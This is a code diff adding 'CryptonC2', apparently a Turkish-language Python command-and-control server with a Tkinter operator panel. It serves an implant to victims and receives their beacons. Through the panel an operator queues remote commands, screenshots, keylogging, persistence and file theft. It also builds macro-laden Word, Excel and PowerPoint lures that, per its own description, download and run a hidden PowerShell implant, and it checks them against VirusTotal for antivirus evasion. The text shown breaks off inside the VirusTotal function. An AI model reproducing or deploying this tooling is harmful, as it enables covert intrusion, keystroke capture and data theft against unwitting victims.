@@ -1,0 +1,846 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+CryptonC2 v1.0 - Komuta ve Kontrol Merkezi
+- HTTPS beacon sunucusu (8443)  : implantlar baglanir, gorev alir
+- HTTP dosya sunucusu (8080)    : implant.py dagitimi + dosya transferi
+- Makro dokuman uretici         : Word/Excel/PowerPoint (AV dostu)
+- VirusTotal entegrasyonu       : uretilen dokumani taratip kanit uretir
+- Tkinter operator paneli       : CamExp / EvilTwin ile ayni tema
+
+Kullanim (Kali): python3 crypton_c2.py   (root gerekmez)
+Kurban makinede: makro dokuman acilir -> implant otomatik baglanir
+"""
+
+import tkinter as tk
+from tkinter import ttk, messagebox, scrolledtext, filedialog
+import tkinter.simpledialog
+import json
+import os
+import re
+import shutil
+import socket
+import ssl
+import subprocess
+import tempfile
+import threading
+import time
+import hashlib
+import http.server
+import urllib.request
+import urllib.error
+
+import docgen
+
+CERT_DIR = os.path.join(tempfile.gettempdir(), "crypton_c2_certs")
+HTTPS_PORT = 8443
+HTTP_PORT = 8080
+FILES_DIR = os.path.join(os.path.dirname(os.path.abspath(__file__)), "files")
+RECEIVED_DIR = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                            "received")
+IMPLANT_FILE = os.path.join(os.path.dirname(os.path.abspath(__file__)),
+                            "crypton_implant.py")
+
+ASCII_CRYPTON = r"""
+  ____ ____ ____ ____ ____ ____ ____ ____
+ ||C |||R |||Y |||P |||T |||O |||N |||C |||2 ||
+ ||__|||__|||__|||__|||__|||__|||__|||__|||__||
+ |/__\|/__\|/__\|/__\|/__\|/__\|/__\|/__\|/__\|
+"""
+
+GREEN_SHADES = ["#00ff41", "#39ff14", "#00c853", "#a8ff60", "#00e676", "#7CFC00"]
+
+VT_API_URL = "https://www.virustotal.com/api/v3"
+
+
+def find_openssl():
+    p = shutil.which("openssl")
+    if p:
+        return p
+    for c in (r"C:\Program Files\Git\usr\bin\openssl.exe",
+              r"C:\Program Files (x86)\Git\usr\bin\openssl.exe"):
+        if os.path.exists(c):
+            return c
+    return None
+
+
+def ensure_certs(log=None):
+    crt = os.path.join(CERT_DIR, "server.crt")
+    key = os.path.join(CERT_DIR, "server.key")
+    if os.path.exists(crt) and os.path.exists(key):
+        return crt, key
+    openssl = find_openssl()
+    if not openssl:
+        if log:
+            log("⚠ openssl bulunamadi - HTTPS beacon baslamaz. "
+                "Kali: sudo apt install openssl")
+        return None
+    os.makedirs(CERT_DIR, exist_ok=True)
+    cmd = (f'"{openssl}" req -x509 -newkey rsa:2048 -nodes '
+           f'-keyout "{key}" -out "{crt}" -days 3650 '
+           f'-subj "/CN=crypton-c2"')
+    r = subprocess.run(cmd, shell=True, capture_output=True, text=True)
+    if r.returncode != 0:
+        if log:
+            log(f"⚠ Sertifika hatasi: {r.stderr[:200]}")
+        return None
+    if log:
+        log("🔐 TLS sertifikasi uretildi (self-signed).")
+    return crt, key
+
+
+def get_local_ip():
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80))
+        ip = s.getsockname()[0]
+        s.close()
+        return ip
+    except Exception:
+        return "127.0.0.1"
+
+
+# ------------------------------------------------------------
+#  Sunucular
+# ------------------------------------------------------------
+APP = None   # main() icinde atanir
+
+
+class BeaconHandler(http.server.BaseHTTPRequestHandler):
+    """HTTPS 8443: implant beacon'lari."""
+
+    def _send_json(self, obj):
+        data = json.dumps(obj).encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+    def do_POST(self):
+        if self.path != "/beacon":
+            self.send_error(404)
+            return
+        length = int(self.headers.get("Content-Length", 0) or 0)
+        try:
+            data = json.loads(self.rfile.read(length).decode("utf-8",
+                                                             "replace"))
+        except Exception:
+            self.send_error(400)
+            return
+        tasks = APP.handle_beacon(data, self.client_address[0])
+        self._send_json({"tasks": tasks})
+
+    def log_message(self, *a):
+        pass
+
+
+class PayloadHandler(http.server.BaseHTTPRequestHandler):
+    """HTTP 8080: implant.py dagitimi, dosya ceke/gonderme."""
+
+    def _serve_file(self, path, ctype="application/octet-stream"):
+        try:
+            with open(path, "rb") as fh:
+                data = fh.read()
+        except Exception:
+            self.send_error(404)
+            return
+        self.send_response(200)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+    def do_GET(self):
+        if self.path.startswith("/implant.py"):
+            self._serve_implant()
+        elif self.path.startswith("/file/"):
+            name = os.path.basename(self.path[6:])
+            path = os.path.join(FILES_DIR, name)
+            self._serve_file(path)
+        else:
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.end_headers()
+            self.wfile.write(b"CryptonC2 file service")
+
+    def do_POST(self):
+        if self.path.startswith("/upload"):
+            from urllib.parse import urlparse, parse_qs
+            qs = parse_qs(urlparse(self.path).query)
+            name = (qs.get("name", ["file.bin"])[0])[:128]
+            iid = qs.get("id", ["?"])[0][:16]
+            length = int(self.headers.get("Content-Length", 0) or 0)
+            data = self.rfile.read(length)
+            os.makedirs(RECEIVED_DIR, exist_ok=True)
+            safe = re.sub(r"[^A-Za-z0-9._-]", "_", name)
+            out = os.path.join(RECEIVED_DIR, f"{iid}_{safe}")
+            with open(out, "wb") as fh:
+                fh.write(data)
+            APP.log(f"📥 {iid} dosya gonderdi: {safe} ({len(data)} bayt) "
+                    f"-> {out}")
+            self.send_response(200)
+            self.end_headers()
+        else:
+            self.send_error(404)
+
+    def _serve_implant(self):
+        try:
+            with open(IMPLANT_FILE, "r", encoding="utf-8") as fh:
+                src = fh.read()
+        except Exception:
+            self.send_error(500)
+            return
+        src = src.replace("{{C2_HOST}}", APP.c2_ip.get().strip())
+        data = src.encode("utf-8")
+        self.send_response(200)
+        self.send_header("Content-Type", "text/x-python")
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+    def log_message(self, *a):
+        pass
+
+
+# ------------------------------------------------------------
+#  GUI
+# ------------------------------------------------------------
+class CryptonC2App:
+    # CamExp / EvilTwin ile ayni tema
+    C_BG      = "#0d1117"
+    C_PANEL   = "#161b22"
+    C_PANEL2  = "#1c2128"
+    C_BORDER  = "#30363d"
+    C_TEXT    = "#e6edf3"
+    C_DIM     = "#8b949e"
+    C_ACCENT  = "#00ff41"
+    C_BLUE    = "#58a6ff"
+    C_YELLOW  = "#d29922"
+    C_RED     = "#f85149"
+
+    def __init__(self, root):
+        self.root = root
+        root.title("CryptonC2 v1.0 — Komuta ve Kontrol Merkezi")
+        root.geometry("1060x860")
+        root.minsize(940, 720)
+        root.configure(bg=self.C_BG)
+
+        self.implants = {}          # id -> {info, ip, last}
+        self.tasks = {}             # id -> [task, ...]
+        self.lock = threading.Lock()
+        self.servers = []
+        self.running = False
+        self.vt_cancel = threading.Event()
+
+        self.setup_ui()
+        self.build_banner()
+        self.log("ℹ C2 hazir — 'Sunucuyu Baslat' ile beacon kanalini ac.")
+
+    # ---------- banner ----------
+    def build_banner(self):
+        self._banner_text = "\n".join(
+            ln for ln in ASCII_CRYPTON.splitlines() if ln.strip())
+        self.banner_label = tk.Label(self.root, text="",
+                                     justify="center",
+                                     font=("Courier New", 10, "bold"),
+                                     fg=self.C_ACCENT, bg=self.C_BG)
+        self.banner_label.pack(pady=(6, 0))
+        self._reveal = 0
+        self._done = False
+        self._idx = 0
+        self._animate()
+
+    def _animate(self):
+        if not self._done:
+            self._reveal += 5
+            self.banner_label.configure(text=self._banner_text[:self._reveal])
+            if self._reveal >= len(self._banner_text):
+                self._done = True
+            self.root.after(30, self._animate)
+        else:
+            self._idx = (self._idx + 1) % len(GREEN_SHADES)
+            self.banner_label.configure(fg=GREEN_SHADES[self._idx])
+            self.root.after(600, self._animate)
+
+    # ---------- UI ----------
+    def setup_ui(self):
+        s = ttk.Style()
+        s.theme_use("clam")
+        s.configure("TFrame", background=self.C_BG)
+        s.configure("Panel.TFrame", background=self.C_PANEL)
+        s.configure("TLabel", background=self.C_BG, foreground=self.C_TEXT,
+                    font=("Segoe UI", 10))
+        s.configure("Panel.TLabel", background=self.C_PANEL,
+                    foreground=self.C_TEXT, font=("Segoe UI", 10))
+        s.configure("Title.TLabel", background=self.C_BG,
+                    foreground=self.C_ACCENT,
+                    font=("Segoe UI Semibold", 13))
+        s.configure("Dim.TLabel", background=self.C_PANEL,
+                    foreground=self.C_DIM, font=("Segoe UI", 9))
+        s.configure("Status.TLabel", background=self.C_PANEL2,
+                    foreground=self.C_DIM, font=("Consolas", 9))
+        s.configure("Crypton.TButton", background="#238636",
+                    foreground="#ffffff", font=("Segoe UI Semibold", 10),
+                    borderwidth=0, focusthickness=0, padding=(14, 7))
+        s.map("Crypton.TButton",
+              background=[("active", "#2ea043"), ("disabled", "#21262d")],
+              foreground=[("disabled", "#6e7681")])
+        s.configure("Danger.TButton", background="#b62324",
+                    foreground="#ffffff", font=("Segoe UI Semibold", 10),
+                    borderwidth=0, focusthickness=0, padding=(14, 7))
+        s.map("Danger.TButton",
+              background=[("active", "#da3633"), ("disabled", "#21262d")])
+        s.configure("Blue.TButton", background="#1f6feb",
+                    foreground="#ffffff", font=("Segoe UI Semibold", 10),
+                    borderwidth=0, focusthickness=0, padding=(14, 7))
+        s.map("Blue.TButton",
+              background=[("active", "#388bfd"), ("disabled", "#21262d")])
+        s.configure("Ghost.TButton", background=self.C_PANEL2,
+                    foreground=self.C_TEXT, font=("Segoe UI", 9),
+                    borderwidth=0, padding=(10, 5))
+        s.map("Ghost.TButton", background=[("active", self.C_BORDER)])
+        s.configure("TEntry", fieldbackground=self.C_PANEL2,
+                    foreground=self.C_TEXT, insertcolor=self.C_TEXT,
+                    bordercolor=self.C_BORDER, lightcolor=self.C_BORDER,
+                    darkcolor=self.C_BORDER, padding=5)
+        s.map("TEntry", bordercolor=[("focus", self.C_BLUE)])
+        s.configure("TRadiobutton", background=self.C_PANEL,
+                    foreground=self.C_TEXT, focuscolor=self.C_ACCENT,
+                    font=("Segoe UI", 9))
+        s.map("TRadiobutton", background=[("active", self.C_PANEL)])
+        s.configure("TNotebook", background=self.C_BG, borderwidth=0,
+                    tabmargins=[10, 6, 10, 0])
+        s.configure("TNotebook.Tab", background=self.C_PANEL,
+                    foreground=self.C_DIM, font=("Segoe UI Semibold", 10),
+                    padding=(18, 8), borderwidth=0)
+        s.map("TNotebook.Tab",
+              background=[("selected", self.C_PANEL2)],
+              foreground=[("selected", self.C_ACCENT)])
+        s.configure("Treeview", background=self.C_PANEL2,
+                    foreground=self.C_TEXT, fieldbackground=self.C_PANEL2,
+                    rowheight=26, font=("Consolas", 9), borderwidth=0)
+        s.configure("Treeview.Heading", background=self.C_PANEL,
+                    foreground=self.C_ACCENT,
+                    font=("Segoe UI Semibold", 9), borderwidth=0,
+                    padding=(6, 6))
+        s.map("Treeview", background=[("selected", "#1f6feb")],
+              foreground=[("selected", "#ffffff")])
+
+        head = tk.Frame(self.root, bg=self.C_BG)
+        head.pack(fill="x", padx=14, pady=(8, 2))
+        ttk.Label(head, text="🎛 CryptonC2", style="Title.TLabel"
+                  ).pack(side="left")
+        tk.Label(head, text="v1.0", bg=self.C_PANEL, fg=self.C_ACCENT,
+                 font=("Consolas", 9, "bold"), padx=8, pady=2,
+                 highlightthickness=1, highlightbackground=self.C_BORDER
+                 ).pack(side="left", padx=8)
+        ttk.Label(head, text="Implant Komuta & Kontrol Merkezi",
+                  style="Dim.TLabel").pack(side="right")
+
+        tk.Frame(self.root, bg=self.C_BORDER, height=1).pack(
+            fill="x", padx=14, pady=4)
+
+        nb = ttk.Notebook(self.root)
+        nb.pack(fill="both", expand=True, padx=14, pady=6)
+        tab_impl = ttk.Frame(nb, style="Panel.TFrame")
+        tab_payload = ttk.Frame(nb, style="Panel.TFrame")
+        tab_keylog = ttk.Frame(nb)
+        tab_log = ttk.Frame(nb)
+        nb.add(tab_impl, text="  İmplantlar  ")
+        nb.add(tab_payload, text="  Payload Üretici  ")
+        nb.add(tab_keylog, text="  Keylogger  ")
+        nb.add(tab_log, text="  Loglar  ")
+
+        self.build_implant_tab(tab_impl)
+        self.build_payload_tab(tab_payload)
+        self.build_keylog_tab(tab_keylog)
+        self.build_log_tab(tab_log)
+
+        self.status_bar = ttk.Label(self.root,
+                                    text="● Hazir — sunucu kapali",
+                                    style="Status.TLabel", anchor="w",
+                                    padding=(12, 6))
+        self.status_bar.pack(fill="x", side="bottom")
+
+    def build_implant_tab(self, f):
+        # sunucu cubugu
+        srv = tk.Frame(f, bg=self.C_PANEL)
+        srv.pack(fill="x", padx=12, pady=(12, 8))
+        self.start_srv_btn = ttk.Button(srv, text="▶  SUNUCUYU BAŞLAT",
+                                        style="Crypton.TButton",
+                                        command=self.toggle_server)
+        self.start_srv_btn.pack(side="left", padx=(0, 10))
+        ttk.Label(srv, text="C2 IP:", style="Panel.TLabel"
+                  ).pack(side="left", padx=(0, 4))
+        self.c2_ip = tk.StringVar(value=get_local_ip())
+        ttk.Entry(srv, textvariable=self.c2_ip, width=16).pack(
+            side="left", padx=(0, 10))
+        ttk.Label(srv,
+                  text=f"beacon: https://IP:{HTTPS_PORT}  •  "
+                       f"dosya: http://IP:{HTTP_PORT}",
+                  style="Dim.TLabel").pack(side="left")
+
+        # implant tablosu
+        wrap = tk.Frame(f, bg=self.C_BG)
+        wrap.pack(fill="both", expand=True, padx=12, pady=(0, 6))
+        cols = ("ID", "IP", "Kullanıcı", "OS", "Son Beacon", "Durum")
+        self.tree = ttk.Treeview(wrap, columns=cols, show="headings",
+                                 height=7)
+        for c, w, a in zip(cols, (90, 130, 140, 240, 110, 130), "wwwwwc"):
+            self.tree.heading(c, text=c, anchor=a)
+            self.tree.column(c, width=w, anchor=a)
+        self.tree.pack(side="left", fill="both", expand=True)
+        self.tree.tag_configure("live", foreground=self.C_ACCENT)
+        self.tree.tag_configure("idle", foreground=self.C_YELLOW)
+        self.tree.bind("<<TreeviewSelect>>", self.on_select_implant)
+
+        # komut cubugu
+        cmdf = tk.Frame(f, bg=self.C_PANEL)
+        cmdf.pack(fill="x", padx=12, pady=(0, 6))
+        ttk.Label(cmdf, text="Komut:", style="Panel.TLabel"
+                  ).pack(side="left", padx=(0, 6))
+        self.cmd_entry = ttk.Entry(cmdf)
+        self.cmd_entry.pack(side="left", fill="x", expand=True, padx=(0, 8))
+        self.cmd_entry.bind("<Return>", lambda e: self.send_exec())
+        ttk.Button(cmdf, text="▶  Çalıştır", style="Crypton.TButton",
+                   command=self.send_exec).pack(side="left", padx=(0, 8))
+
+        quick = tk.Frame(f, bg=self.C_PANEL)
+        quick.pack(fill="x", padx=12, pady=(0, 6))
+        for text, style, cmd in (
+                ("📸 Ekran Görüntüsü", "Blue.TButton", self.send_screenshot),
+                ("⌨ Keylogger ON", "Ghost.TButton",
+                 lambda: self.send_simple("keylog", "on")),
+                ("⌨ Keylogger OFF", "Ghost.TButton",
+                 lambda: self.send_simple("keylog", "off")),
+                ("🔒 Persist", "Ghost.TButton",
+                 lambda: self.send_simple("persist", "")),
+                ("⏹ Implantı Kapat", "Danger.TButton",
+                 lambda: self.send_simple("die", ""))):
+            ttk.Button(quick, text=text, style=style, command=cmd
+                       ).pack(side="left", padx=(0, 6))
+        ttk.Button(quick, text="📥 Dosya Çek (hedef→C2)",
+                   style="Ghost.TButton",
+                   command=self.ask_download).pack(side="left", padx=(0, 6))
+        ttk.Button(quick, text="📤 Dosya Gönder (C2→hedef)",
+                   style="Ghost.TButton",
+                   command=self.ask_fetch).pack(side="left")
+
+        ttk.Label(f, text="Komut örnekleri:  dir  •  "
+                          "whoami  •  PS> Get-Process  •  "
+                          "download C:\\Users\\ali\\Desktop\\notlar.txt",
+                  style="Dim.TLabel").pack(anchor="w", padx=12, pady=(0, 4))
+
+        # cikti paneli
+        ttk.Label(f, text="Seçili implant çıktısı:", style="Dim.TLabel"
+                  ).pack(anchor="w", padx=12)
+        self.out_box = scrolledtext.ScrolledText(
+            f, bg=self.C_PANEL2, fg=self.C_TEXT, font=("Consolas", 9),
+            state="disabled", bd=0, height=8, padx=8, pady=6)
+        self.out_box.pack(fill="both", expand=True, padx=12, pady=(2, 12))
+
+    def build_payload_tab(self, f):
+        box = tk.Frame(f, bg=self.C_PANEL, highlightthickness=1,
+                       highlightbackground=self.C_BORDER)
+        box.pack(fill="x", padx=12, pady=(12, 8))
+        ttk.Label(box, text="MAKRO DOKUMAN ÜRETİCİ", style="Dim.TLabel"
+                  ).pack(anchor="w", padx=12, pady=(10, 2))
+
+        row1 = tk.Frame(box, bg=self.C_PANEL)
+        row1.pack(fill="x", padx=12, pady=(4, 6))
+        self.doc_kind = tk.StringVar(value="word")
+        for text, val in (("📄 Word (.docm)", "word"),
+                          ("📊 Excel (.xlsm)", "excel"),
+                          ("📽 PowerPoint (.pptm)", "powerpoint")):
+            ttk.Radiobutton(row1, text=text, variable=self.doc_kind,
+                            value=val).pack(side="left", padx=(0, 14))
+        ttk.Label(row1, text="Dosya adı:", style="Panel.TLabel"
+                  ).pack(side="left", padx=(10, 4))
+        self.doc_name = ttk.Entry(row1, width=28)
+        self.doc_name.insert(0, "Crypton_Rapor")
+        self.doc_name.pack(side="left")
+
+        row2 = tk.Frame(box, bg=self.C_PANEL)
+        row2.pack(fill="x", padx=12, pady=(4, 6))
+        ttk.Label(row2, text="C2 URL (makro bunu okur):",
+                  style="Panel.TLabel").pack(side="left", padx=(0, 6))
+        self.payload_url = tk.StringVar(value="")
+        ttk.Entry(row2, textvariable=self.payload_url, width=40
+                  ).pack(side="left", padx=(0, 10))
+        self.gen_btn = ttk.Button(row2, text="🔨  DOKÜMAN ÜRET",
+                                  style="Crypton.TButton",
+                                  command=self.generate_payload)
+        self.gen_btn.pack(side="left", padx=(0, 8))
+        ttk.Button(row2, text="🔬  VirusTotal Taraması",
+                   style="Blue.TButton",
+                   command=self.vt_scan_last).pack(side="left")
+
+        ttk.Label(box, text="VBA makrosu dokümanın 'CryptonC2' özel "
+                            "özelliğinden adresi okur, gizli PowerShell "
+                            "implantı indirir, çalıştırır ve kalıcılık "
+                            "kurar.", style="Dim.TLabel"
+                  ).pack(anchor="w", padx=12, pady=(2, 10))
+
+        ttk.Label(f, text="VirusTotal anahtarı: vt_key.txt (repo dışı)",
+                  style="Dim.TLabel").pack(anchor="w", padx=12)
+
+    def build_keylog_tab(self, f):
+        self.keylog_box = scrolledtext.ScrolledText(
+            f, bg=self.C_PANEL2, fg="#f9e2af", font=("Consolas", 10),
+            state="disabled", bd=0, padx=10, pady=8)
+        self.keylog_box.pack(fill="both", expand=True, padx=12, pady=12)
+        ttk.Button(f, text="🗑  Kayıtları Temizle", style="Danger.TButton",
+                   command=self.clear_keylog).pack(pady=(0, 10))
+
+    def build_log_tab(self, f):
+        self.log_box = scrolledtext.ScrolledText(
+            f, bg=self.C_PANEL2, fg=self.C_TEXT,
+            insertbackground=self.C_ACCENT, font=("Consolas", 10),
+            state="disabled", bd=0, padx=10, pady=8)
+        self.log_box.pack(fill="both", expand=True, padx=12, pady=12)
+        for tag, color in (("ok", self.C_ACCENT), ("warn", self.C_YELLOW),
+                           ("err", self.C_RED), ("info", self.C_BLUE),
+                           ("plain", self.C_TEXT)):
+            self.log_box.tag_configure(tag, foreground=color)
+
+    # ---------- log / durum ----------
+    def log(self, msg):
+        def _app():
+            try:
+                self.log_box.configure(state="normal")
+                tag = "plain"
+                if any(e in msg for e in ("✅", "💥", "🔓", "💾", "✓",
+                                          "🟢", "📥")):
+                    tag = "ok"
+                elif "⚠" in msg or "⌨" in msg or "📍" in msg:
+                    tag = "warn"
+                elif any(e in msg for e in ("✖", "❌", "hata", "Hata")):
+                    tag = "err"
+                elif any(e in msg for e in ("ℹ", "🎯", "▶", "👤", "🧬")):
+                    tag = "info"
+                self.log_box.insert("end",
+                                    f"[{time.strftime('%H:%M:%S')}] "
+                                    f"{msg}\n", tag)
+                self.log_box.see("end")
+                self.log_box.configure(state="disabled")
+                self.status_bar.configure(text=f"● {msg}")
+            except Exception:
+                pass
+        self.root.after(0, _app)
+
+    # ---------- sunucu ----------
+    def toggle_server(self):
+        if self.running:
+            self.stop_server()
+        else:
+            self.start_server()
+
+    def start_server(self):
+        if self.running:
+            return
+        certs = ensure_certs(log=self.log)
+        if not certs:
+            messagebox.showerror("Hata", "openssl bulunamadi! "
+                                         "Kali: sudo apt install openssl")
+            return
+        if not self.c2_ip.get().strip():
+            self.c2_ip.set(get_local_ip())
+        self.payload_url.set(f"http://{self.c2_ip.get().strip()}:{HTTP_PORT}")
+        try:
+            crt, key = certs
+            httpd = http.server.ThreadingHTTPServer(("0.0.0.0", HTTPS_PORT),
+                                                    BeaconHandler)
+            ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+            ctx.load_cert_chain(crt, key)
+            httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
+            self.servers.append(httpd)
+            threading.Thread(target=httpd.serve_forever,
+                             daemon=True).start()
+
+            httpd2 = http.server.ThreadingHTTPServer(("0.0.0.0", HTTP_PORT),
+                                                     PayloadHandler)
+            self.servers.append(httpd2)
+            threading.Thread(target=httpd2.serve_forever,
+                             daemon=True).start()
+        except OSError as e:
+            messagebox.showerror(
+                "Hata", f"Port meşgul olabilir: {e}\n"
+                        f"Kontrol: ss -tlnp | grep {HTTPS_PORT}")
+            return
+        self.running = True
+        self.start_srv_btn.configure(text="⏹  SUNUCUYU DURDUR")
+        self.log(f"🟢 C2 aktif! beacon: https://"
+                 f"{self.c2_ip.get().strip()}:{HTTPS_PORT}/beacon — "
+                 f"implant dagitimi: http://{self.c2_ip.get().strip()}:"
+                 f"{HTTP_PORT}/implant.py")
+        self.log("ℹ Payload Üretici sekmesinden makro doküman üret, "
+                 "hedefe gönder, implant burada görünecek.")
+
+    def stop_server(self):
+        for srv in self.servers:
+            try:
+                srv.shutdown()
+                srv.server_close()
+            except Exception:
+                pass
+        self.servers.clear()
+        self.running = False
+        self.start_srv_btn.configure(text="▶  SUNUCUYU BAŞLAT")
+        self.log("⏹ Sunucu durduruldu. (Implantlar tekrar bağlanmayı "
+                 "deneyecek)")
+
+    # ---------- beacon isleme (server thread'den cagrilir) ----------
+    def handle_beacon(self, data, ip):
+        iid = str(data.get("id", "?"))[:16]
+        info = data.get("info", {})
+        with self.lock:
+            if iid not in self.implants:
+                self.implants[iid] = {"info": info, "ip": ip,
+                                      "last": time.time()}
+                self.tasks[iid] = []
+                self.root.after(0, lambda i=iid: self._on_new_implant(i))
+            else:
+                self.implants[iid]["last"] = time.time()
+                self.implants[iid]["ip"] = ip
+                if info:
+                    self.implants[iid]["info"] = info
+            tasks = list(self.tasks.get(iid, []))
+            self.tasks[iid] = []
+        # sonuclari GUI'ye aktar
+        for r in data.get("results", []):
+            self._handle_result(iid, r)
+        self.root.after(0, self._refresh_tree)
+        return tasks
+
+    def _on_new_implant(self, iid):
+        info = self.implants[iid]["info"]
+        self.log(f"👤 YENİ İMPLANT BAĞLANDI: {iid} — {info.get('user')}@"
+                 f"{info.get('host')} ({info.get('ip')}) "
+                 f"[{info.get('os', '?')}]")
+
+    def _handle_result(self, iid, r):
+        rtype = r.get("type")
+        if rtype == "keylog":
+            data = r.get("data", "")
+            def _app():
+                self.keylog_box.configure(state="normal")
+                self.keylog_box.insert("end", f"[{iid}] {data}\n")
+                self.keylog_box.see("end")
+                self.keylog_box.configure(state="disabled")
+            self.root.after(0, _app)
+            self.log(f"⌨ {iid} tuş kaydi: {len(data)} karakter")
+        elif rtype == "exec":
+            self.log(f"🧬 {iid} çıktı ({r.get('cmd', '')[:40]}): "
+                     f"{(r.get('data') or '')[:120]}")
+            def _app():
+                self.out_box.configure(state="normal")
+                self.out_box.insert("end",
+                                    f"--- {r.get('cmd', '')} ---\n"
+                                    f"{r.get('data', '')}\n\n")
+                self.out_box.see("end")
+                self.out_box.configure(state="disabled")
+            self.root.after(0, _app)
+        else:
+            self.log(f"ℹ {iid}: {r.get('data', '')}")
+
+    def _refresh_tree(self):
+        for i in self.tree.get_children():
+            self.tree.delete(i)
+        now = time.time()
+        with self.lock:
+            items = list(self.implants.items())
+        for iid, c in items:
+            age = int(now - c["last"])
+            alive = age < 20
+            info = c["info"]
+            status = "🟢 bağlı" if alive else f"🟡 {age} sn sessiz"
+            self.tree.insert("", "end", iid=iid,
+                             values=(iid, c["ip"], info.get("user", "?"),
+                                     (info.get("os", "?"))[:36],
+                                     f"{age} sn önce", status),
+                             tags=("live" if alive else "idle",))
+
+    def _selected_implant(self):
+        sel = self.tree.selection()
+        return sel[0] if sel else None
+
+    def _queue_task(self, task):
+        iid = self._selected_implant()
+        if not iid:
+            messagebox.showinfo("Bilgi", "Önce listeden bir implant seç.")
+            return None
+        with self.lock:
+            self.tasks.setdefault(iid, []).append(task)
+        return iid
+
+    # ---------- komut gonderme ----------
+    def send_exec(self):
+        cmd = self.cmd_entry.get().strip()
+        if not cmd:
+            return
+        self.cmd_entry.delete(0, "end")
+        if cmd.lower().startswith("ps> "):
+            self._queue_task({"cmd": "ps", "arg": cmd[4:]})
+        elif cmd.lower().startswith("download "):
+            self._queue_task({"cmd": "download", "arg": cmd[9:]})
+        else:
+            self._queue_task({"cmd": "exec", "arg": cmd})
+
+    def send_screenshot(self):
+        if self._queue_task({"cmd": "screenshot", "arg": ""}):
+            self.log("📸 ekran goruntusu gorevi kuyruğa alindi")
+
+    def send_simple(self, action, arg):
+        if self._queue_task({"cmd": action, "arg": arg}):
+            self.log(f"ℹ '{action}' gorevi kuyruğa alindi")
+
+    def ask_download(self):
+        path = tk.simpledialog.askstring(
+            "Dosya Çek", "Hedef makinedeki dosya yolu:",
+            parent=self.root)
+        if path:
+            self._queue_task({"cmd": "download", "arg": path.strip()})
+
+    def ask_fetch(self):
+        path = filedialog.askopenfilename(title="Gönderilecek dosyayı seç")
+        if path:
+            name = os.path.basename(path)
+            os.makedirs(FILES_DIR, exist_ok=True)
+            shutil.copy(path, os.path.join(FILES_DIR, name))
+            self._queue_task({"cmd": "fetch", "arg": name})
+            self.log(f"📤 {name} dosya servis kuyruguna eklendi "
+                     f"(hedef %APPDATA%\\CryptonSvc'ye indirecek)")
+
+    def on_select_implant(self, event):
+        self.out_box.configure(state="normal")
+        self.out_box.delete("1.0", "end")
+        self.out_box.configure(state="disabled")
+
+    def clear_keylog(self):
+        self.keylog_box.configure(state="normal")
+        self.keylog_box.delete("1.0", "end")
+        self.keylog_box.configure(state="disabled")
+
+    # ---------- payload uretimi ----------
+    def generate_payload(self):
+        c2 = self.payload_url.get().strip() or \
+            f"http://{self.c2_ip.get().strip()}:{HTTP_PORT}"
+        kind = self.doc_kind.get()
+        name = self.doc_name.get().strip() or None
+        try:
+            path = docgen.make_payload(kind, c2, filename=name)
+            self.log(f"🔨 Dokuman uretildi: {path}  (C2: {c2})")
+            self.log("ℹ Dosyayi hedef makineye gonder, acilmasinda "
+                     "makrolari etkinlestirmesini bekle — implant "
+                     "burada belirecek.")
+            self.last_payload = path
+            messagebox.showinfo("Dokuman Üretildi",
+                                f"Dosya: {path}\nC2: {c2}")
+        except Exception as e:
+            self.log(f"❌ Dokuman uretimi hatasi: {e}")
+            messagebox.showerror("Hata", str(e))
+
+    # ---------- VirusTotal ----------
+    def _vt_key(self):
+        base = os.path.dirname(os.path.abspath(__file__))
+        for p in (os.path.join(base, "vt_key.txt"), "vt_key.txt"):
+            if os.path.exists(p):
+                with open(p) as fh:
+                    k = fh.read().strip()
+                    if k:
+                        return k
+        return None
+
+    def vt_scan_last(self):
+        path = getattr(self, "last_payload", None)
+        if not path or not os.path.exists(path):
+            messagebox.showinfo("Bilgi", "Önce bir doküman üretin.")
+            return
+        key = self._vt_key()
+        if not key:
+            messagebox.showinfo("Bilgi", "vt_key.txt bulunamadi — "
+                                         "VirusTotal API anahtarini "
+                                         "vt_key.txt dosyasina yazin.")
+            return
+        self.vt_cancel.clear()
+        threading.Thread(target=self._vt_worker, args=(path, key),
+                         daemon=True).start()
+
+    def _vt_worker(self, path, key):
+        try:
+            self.log(f"🔬 VirusTotal'a yukleniyor: {os.path.basename(path)}")
+            boundary = "CryptonVTFormBoundary"
+            with open(path, "rb") as fh:
+                data = fh.read()
+            body = (f"--{boundary}\r\n"
+                    f'Content-Disposition: form-data; name="file"; '
+                    f'filename="{os.path.basename(path)}"\r\n'
+                    f"Content-Type: application/octet-stream\r\n\r\n"
+                    ).encode() + data + f"\r\n--{boundary}--\r\n".encode()
+            req = urllib.request.Request(
+                f"{VT_API_URL}/files", data=body, method="POST",
+                headers={"x-apikey": key,
+                         "Content-Type":
+                         f"multipart/form-data; boundary={boundary}"})
+            resp = urllib.request.urlopen(req, timeout=60)
+            scan_id = json.loads(resp.read()).get("data", {}).get("id")
+            if not scan_id:
+                self.log("⚠ VT: scan id alinamadi")
+                return
+            self.log("⏳ VT analizi bekleniyor...")
+            for _ in range(40):
+                if self.vt_cancel.is_set():
+                    return
+                time.sleep(5)
+                try:
+                    req = urllib.request.Request(
+                        f"{VT_API_URL}/analyses/{scan_id}",
+                        headers={"x-apikey": key})
+                    r = json.loads(urllib.request.urlopen(req,
+                                                          timeout=30).read())
+                    st = r.get("data", {}).get("attributes", {})
+                    if st.get("status") == "completed":
+                        stats = st.get("stats", {})
+                        malicious = stats.get("malicious", 0)
+                        suspicious = stats.get("suspicious", 0)
+                        total = sum(stats.values())
+                        sha = st.get("meta", {}).get("file_info", {}) \
+                            .get("sha256", "")
+                        self.log(f"🟢 VIRUSTOTAL SONUC: "
+                                 f"{malicious}/{total} motor zararli "
+                                 f"buldu, {suspicious} supheli")
